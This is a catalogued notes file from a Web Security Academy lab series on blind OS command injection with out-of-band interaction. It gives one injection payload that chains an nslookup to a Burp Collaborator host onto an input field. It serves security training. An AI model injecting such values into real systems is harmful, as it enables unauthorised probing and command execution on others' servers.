@@ -1,0 +1,25 @@
+id: wsa/command-injection/lab-04/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Command Injection
+tags:
+- wsa
+- command-injection
+source_repo: Web-Security-Academy-Series
+source_path: command-injection/lab-04/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/command-injection/lab-04/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 98c50cd239241d973afa609b583c2c46ee103c9a71f175d8024a417278492bc2
+ingest_hash: 98c50cd239241d973afa609b583c2c46ee103c9a71f175d8024a417278492bc2
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #4 - Blind OS command injection with out-of-band interaction
+
+  Target Goal - Exploit blind OS command injection to issue a DNS lookup to Burp Collaborator
+
+  Analysis:
+
+   & nslookup zorh37nyfzjbsg1nog7j9ml6zx5ntc.burpcollaborator.net #
